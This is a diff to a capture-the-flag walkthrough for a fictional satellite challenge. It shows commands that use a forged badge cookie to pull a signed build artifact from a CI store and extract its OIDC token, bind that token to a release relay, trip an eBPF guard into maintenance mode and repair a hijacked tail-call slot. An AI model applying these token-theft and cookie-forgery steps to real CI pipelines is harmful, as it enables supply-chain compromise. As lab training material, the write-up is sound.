@@ -258,73 +258,127 @@ Succesfully completing these steps unlocks a new section on the Frostlink Missio
  
 ---
  
-### Stage 5 — Run the firmware and trip FrostGuard into maintenance ###
+### Stage 5 — Recover the signed OIDC token and bind the candidate ###
 
-Inside the **Sat-Tech Terminal** console we find that we have a number of purpouse built tools we can use:
+Pushing the branch got the firmware *built and signed*, but nothing downstream runs until an **exact run** is bound to the Release Relay. That happens on the **Release handoff console** (`06 Release Relay` in the top nav), which also grants you a **SAT-TECH maintenance terminal** — a locked-down `sat-tech@release-relay` shell on the relay network. Click **OPEN SAT-TECH TERMINAL**.
+
+The terminal ships a small purpose-built toolkit:
 
 ```bash
 sat-tech@release-relay:/home/sat-tech$ ls -la /usr/local/bin/
-total 36
-drwxr-xr-x 1 root root 4096 Aug 27 14:22 .
-drwxr-xr-x 1 root root 4096 Aug 27 13:46 ..
--rwxr-xr-x 1 root root 2376 Aug 17 16:15 bpftool
--rwxr-xr-x 1 root root 3209 Aug 17 16:15 relay-api
--rwxr-xr-x 1 root root   51 Aug 17 16:15 relay-artifact
--rwxr-xr-x 1 root root   40 Aug 17 16:15 relay-status
--rwxr-xr-x 1 root root   46 Aug 17 16:15 relay-verify
--rwxr-xr-x 1 root root 1161 Aug 17 16:15 sat-tech-entrypoint
--rwxr-xr-x 1 root root  280 Aug 17 16:15 sat-uplink-cli
-lrwxrwxrwx 1 root root   17 Aug 27 14:22 vim -> /usr/bin/vim.tiny
-sat-tech@release-relay:/home/sat-tech$ 
+-rwxr-xr-x 1 root root 2376 ... bpftool
+-rwxr-xr-x 1 root root 3209 ... relay-api          # gateway to the relay services
+-rwxr-xr-x 1 root root   51 ... relay-artifact     # -> relay-api GET /v1/accepted-artifact
+-rwxr-xr-x 1 root root   40 ... relay-status       # -> relay-api GET /v1/status  (bpftool dump)
+-rwxr-xr-x 1 root root   46 ... relay-verify       # -> relay-api POST /v1/verify
+-rwxr-xr-x 1 root root  280 ... sat-uplink-cli     # -> relay-api POST /v1/arm
 ```
 
- 
-With a signed build, I bound it to the Release Relay, which validates the Fulcio identity and imports the artifact:
- 
-```js
-await fetch('/api/release-relay/session', {
-  method:'POST', credentials:'include', headers:{'Content-Type':'application/json'},
-  body: JSON.stringify({ oidc_token: OIDC_TOKEN })
-}).then(r=>r.json());
-// -> { authorized: true, artifact_imported: true }
+Their usage is safe to inspect (`cat /usr/local/bin/relay-api`). The MOTD also flags a second, crucial endpoint: *"the assigned FrostForge Git and read-only run-inspection routes are available at `http://localhost:8088`"*. That loopback is served by `/usr/local/libexec/frostforge-loopback-proxy`, a Python listener that whitelists exactly three route families — the repo's git smart-HTTP, plus:
+
+- `GET /frostforge/api/runs` and `/frostforge/api/runs/<id>` — list / inspect CI runs
+- `GET /frostforge/api/artifacts/<id>/download` — download an artifact bundle
+
+Those run/artifact routes are gated by your **operator badge cookie** (the very same `frostnet_access_badge` you forged in Stage 1). The SSH terminal carries no browser cookies, so copy that cookie value out of the browser (DevTools → Application → Cookies, or run `document.cookie` in the console) and paste it into the shell:
+
+```bash
+# the forged operator badge from Stage 1 (base64url of the operator JSON)
+BADGE='eyJjbGVhcmFuY2UiOiJvcGVyYXRvciIsImVtcGxveWVlIjoic2Vhc29uYWwtdHJvbGwtMDQyIiwicm91dGVzIjpbImxhbmRpbmciLCJtaXNzaW9uLWNvbnRyb2wiLCJmcm9zdGZvcmdlIl19'
+
+# 1) find your main-sabotage run and its id
+curl -s -H "Cookie: frostnet_access_badge=$BADGE" http://localhost:8088/frostforge/api/runs | jq .
+
+# 2) inspect that run to get the signed-firmware artifact id
+curl -s -H "Cookie: frostnet_access_badge=$BADGE" http://localhost:8088/frostforge/api/runs/<RUN_ID> | jq .
+
+# 3) download the artifact and extract the workflow OIDC token
+curl -s -H "Cookie: frostnet_access_badge=$BADGE" \
+     http://localhost:8088/frostforge/api/artifacts/<ARTIFACT_ID>/download -o /tmp/sf.zip
+python3 -c "import zipfile; z=zipfile.ZipFile('/tmp/sf.zip'); print(z.namelist()); open('/tmp/oidc.jwt','wb').write(z.read('oidc-token.jwt'))"
+cat /tmp/oidc.jwt; echo
 ```
- 
-Then, from the SAT-TECH maintenance terminal, `relay-verify` re-checks cosign + Rekor + the identity, and the hardware-in-the-loop harness actually *executes* my firmware. The sabotaged telemetry does its job: FrostGuard's abort counter climbs with each `FROS` frame. I compared the status map against my earlier snapshot (the fourth hint again), and:
- 
+
+Step 1 confirms your run (`"branch": "main-sabotage"`, `"conclusion": "success"`); step 2's run detail lists the `signed-firmware` artifact, which contains exactly `frostlink.bin`, `frostlink.bin.sig`, `frostlink.bin.cert`, and `oidc-token.jwt`.
+
+> ⏱️ **Watch the clock.** The workflow OIDC token is valid for only **600 seconds (10 minutes)** from the run. If it has gone stale the bind returns `401 {"detail":"Release handoff identity has expired"}` — just mint a fresh one with an empty commit and grab the newest run's token before binding:
+> ```bash
+> git commit --allow-empty -m "rebuild for fresh OIDC token" && git push
+> ```
+
+Copy the token printed by `cat /tmp/oidc.jwt`, paste it into the **Bind a release candidate** box on the Release handoff console, and click **IMPORT EXACT-RUN CANDIDATE**. (The console `POST`s it to `/api/release-relay/session` as `{"oidc_token":"<jwt>"}`.) On success:
+
 ```
-fg_status[0] = 4   # FROS aborts  (was 0)
-fg_status[1] = 0   # clean FROST frames
+Release artifact imported. Maintenance access established.
 ```
- 
-Four aborts in quick succession → FrostGuard fails open into **maintenance mode** (`xdp_filter_crashed`). The wall is down.
- 
+
+The console then shows an **IMPORTED CANDIDATE** panel (RUN / COMMIT / FILES) and *"Inspection and candidate verification are available in SAT-TECH."*
+
+> **The weakness:** short-lived keyless identities are good hygiene, but the trust decision hinges on possessing *any* valid run token for the signed branch — and an unsigned operator-badge cookie is all it takes to read the artifact store and lift that token out of the build.
+
 ---
- 
-### Stage 6 — Fix the guard the trolls had already sabotaged ###
- 
-Maintenance mode unlocks a read-only sandbox around FrostGuard, and here the tenth hint sends you looking at the **tail-call program array**. (eBPF programs can "tail-call" into other eBPF programs stored in a map, a bit like a jump table.) Slot 1 is meant to be the filesystem-audit guard. Inspecting the live value showed it pointing at the wrong program:
- 
+
+### Stage 6 — Verify, trip FrostGuard, and restore the hijacked guard ###
+
+Everything from here runs in the **SAT-TECH terminal**. First, verify the bound candidate. `relay-verify` re-checks the cosign signature, the Fulcio identity and the Rekor transparency log, then queues the firmware for isolated hardware-in-the-loop (HIL) execution:
+
+```bash
+sat-tech@release-relay:/home/sat-tech$ relay-verify
+[*] Verifying firmware signature with cosign...
+Verified OK
+[+] Signature valid
+[+] Certificate identity: repo:frostlink/sat-firmware:ref:refs/heads/main-sabotage
+[+] Identity authorized for deployment
+[*] Checking Rekor transparency log...
+[+] All checks passed. Release artifact accepted by the uplink controller.
+[+] Exact accepted bytes queued for isolated HIL validation.
 ```
-fg_tail_calls[1] = 0xe9  = 233  -> ice_hide_fs     (malicious — the trolls' hidden-filesystem guard)
-# the approved operations baseline pins this slot to:
-                  0xea  = 234  -> fg_fs_audit       (the legitimate guard)
+
+Now compare FrostGuard against the baseline (hint 4). `relay-status` dumps the live eBPF state via `bpftool`. Take a snapshot *before* running the firmware (every counter zero), then re-check a few seconds after the HIL run — the all-`FROS` telemetry has done its work:
+
+```bash
+sat-tech@release-relay:/home/sat-tech$ relay-status
+...
+$ bpftool map dump pinned /sys/fs/bpf/frostguard/fg_status
+[{ "key": 0, "value": 4 },     # <-- 4 FROS aborts (was 0 in the baseline)
+ { "key": 1, "value": 0 }, ... ]
 ```
- 
-The IDs are stored **little-endian**, and the only way to tell the malicious program from the real one is to compare the live ID against the pinned baseline in the ops record. The maintenance sandbox exposes exactly one write path — an "approved program-array change broker" — which only works while maintenance mode is open:
- 
-```js
-await relay('/v1/frostguard/restore', { key:1, map:"fg_tail_calls", program:"fg_fs_audit" });
-// slot 1 now 0xea (234)  -> tail_call_chain_cleaned
-await relay('/v1/arm', {});
-// -> "Ground Station Alpha has accepted the maintenance artifact. Uplink controls armed."
+
+Four aborts close together → FrostGuard fails open into **maintenance mode**, which unlocks the single write path on the box: the approved program-array change broker.
+
+Next, the hijacked guard (hint 10). The same `relay-status` output dumps the tail-call program array and the loaded programs:
+
+```bash
+$ bpftool map dump pinned /sys/fs/bpf/frostguard/fg_tail_calls
+key: 01 00 00 00  value: f3 00 00 00     # slot 1 (fs-audit) -> 0xf3 = 243
+key: 02 00 00 00  value: f6 00 00 00     # slot 2 (net-audit) -> 0xf6 = 246
+
+$ bpftool prog show pinned /sys/fs/bpf/frostguard/ice_hide_fs
+243: tracepoint  name ice_hide_fs   tag afa784b1bdc9624d     # malicious
+$ bpftool prog show pinned /sys/fs/bpf/frostguard/fg_fs_audit
+244: tracepoint  name fg_fs_audit   tag afa784b1bdc9624d     # approved (identical bytecode!)
 ```
- 
-Uplink controls armed. Now, finally, Mission Control.
- 
-> **The weakness:** an eBPF tail-call map is a quiet, powerful hijack primitive — swap the program ID in a slot and you've rerouted a kernel hook. The only defence is a pinned baseline you can compare against.
- 
+
+Slot 1 points at **`ice_hide_fs` (0xf3 = 243)** instead of the approved **`fg_fs_audit` (0xf4 = 244)**. Program IDs are assigned at load time, so the exact numbers differ per boot — resolve them with `bpftool prog show` as above. The sneaky part: the malicious and legitimate programs share the *identical* `tag` (bytecode), so only the pinned *name/ID* in the slot distinguishes them. Restore the slot **by name** through the broker (this only works while maintenance mode is open):
+
+```bash
+sat-tech@release-relay:/home/sat-tech$ relay-api POST /v1/frostguard/restore '{"key":1,"map":"fg_tail_calls","program":"fg_fs_audit"}'
+FrostGuard program-array slot 1 now points to the pinned fg_fs_audit program.
+The watchdog will validate the repair before clearing the uplink interlock.
+```
+
+Then arm the uplink (`sat-uplink-cli arm` is just a wrapper for the same `POST /v1/arm`):
+
+```bash
+sat-tech@release-relay:/home/sat-tech$ relay-api POST /v1/arm '{}'
+Ground Station Alpha has accepted the maintenance artifact.
+Manual constellation routing is required at Mission Control.
+Uplink controls armed.
+```
+
+> **The weakness:** an eBPF tail-call map is a quiet, powerful hijack primitive — swap the program ID in a slot and you've rerouted a kernel hook. With identical bytecode, the only defence is a pinned baseline (name/ID) to compare the live slot against.
+
 ---
- 
+
 ### Stage 7 — Mission Control: the trace-routing puzzle ###
  
 The Mission Control console presents a 6×6 "Net"/pipes puzzle: each tile carries part of a circuit trace, and you rotate tiles until **every pad is powered** from the central source controller at (3,3). The ninth hint is genuinely good advice for solving it by hand — *"start at the board's edges, where a trace cannot cross the insulation, match neighbouring connections, and work toward the central controller"* — i.e. the border tiles have forced rotations, which constrain their neighbours, and so on inward.
